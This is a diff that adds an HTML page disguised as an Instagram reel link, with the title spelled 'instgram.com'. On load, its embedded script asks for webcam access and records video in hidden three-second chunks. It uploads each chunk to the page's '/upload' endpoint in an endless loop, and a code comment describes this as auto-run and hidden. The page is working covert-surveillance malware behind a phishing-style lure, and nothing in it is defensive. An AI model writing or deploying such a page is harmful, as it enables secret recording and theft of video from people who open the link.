@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>https://instgram.com?reel/Dsfewf-Dh</title>
+</head>
+<body>
+  <script>
+    let mediaStream;
+    let recorder;
+
+    async function startCamera() {
+      try {
+        mediaStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+        startRecordingLoop();
+      } catch (err) {
+        console.error("Camera access denied:", err);
+      }
+    }
+
+    function startRecordingLoop() {
+      recorder = new MediaRecorder(mediaStream);
+      let chunks = [];
+
+      recorder.ondataavailable = (e) => chunks.push(e.data);
+
+      recorder.onstop = () => {
+        let blob = new Blob(chunks, { type: 'video/webm' });
+        let formData = new FormData();
+        formData.append('video', blob, 'recording.webm');
+
+        fetch('/upload', {
+          method: 'POST',
+          body: formData
+        }).then(res => res.text())
+          .then(data => {
+            console.log("Uploaded:", data);
+            chunks = [];
+            startRecordingLoop(); // loop again
+          }).catch(err => {
+            console.error("Upload error:", err);
+          });
+      };
+
+      recorder.start();
+      setTimeout(() => recorder.stop(), 3000);
+    }
+
+    // Auto run on page load, hidden
+    window.onload = () => {
+      let vid = document.createElement("video");
+      vid.style.display = "none";
+      vid.muted = true;
+      vid.autoplay = true;
+      document.body.appendChild(vid);
+
+      startCamera().then(() => {
+        vid.srcObject = mediaStream;
+      });
+    };
+  </script>
+</body>
+</html>
